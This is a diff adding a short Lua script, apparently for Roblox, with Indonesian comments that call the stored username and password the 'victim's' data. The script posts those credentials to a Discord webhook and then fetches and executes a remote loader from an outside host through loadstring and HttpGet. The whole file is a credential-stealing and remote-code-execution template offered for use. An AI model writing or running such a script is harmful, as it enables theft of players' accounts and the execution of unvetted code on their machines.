@@ -1,0 +1,18 @@
+-- Simpan data korban
+local data = {
+    username = "korban",
+    password = "password"
+}
+
+-- Kirim data ke Discord menggunakan webhook
+local webhookUrl = "https://discord.com/api/webhooks/your-webhook-url"
+local payload = {
+    content = "Data korban:\n" .. data.username .. "\n" .. data.password
+}
+local response = game:HttpPost(webhookUrl, payload)
+
+-- Cetak respons dari Discord
+print(response)
+
+-- Jalankan script lainnya
+loadstring(game:HttpGet("https://get.nathub.xyz/loader"))();
